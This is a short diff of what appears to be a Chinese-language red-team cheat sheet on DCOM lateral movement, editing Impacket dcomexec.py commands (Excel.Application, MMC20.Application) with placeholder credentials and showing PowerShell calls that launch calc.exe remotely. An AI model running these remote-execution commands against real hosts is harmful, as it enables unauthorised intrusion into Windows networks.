@@ -463,7 +463,7 @@ $obj.Run("calc.exe")
 **3. Impacket DCOM**  _[linux]_
 _使用Impacket执行_
 ```
-python dcomexec.py -object Excel.Application domain/user:<EMAIL-REDACTED>
+python dcomexec.py -object Excel.Application domain/user:password@target.com
 ```
 
 ---
@@ -487,7 +487,7 @@ $obj.Document.ActiveView.ExecuteShellCommand("cmd.exe",$null,"/c calc.exe","7")
 **2. Impacket执行**  _[linux]_
 _使用Impacket_
 ```
-python dcomexec.py -object MMC20.Application domain/user:<EMAIL-REDACTED>
+python dcomexec.py -object MMC20.Application domain/user:password@target.com
 ```
 
 ---
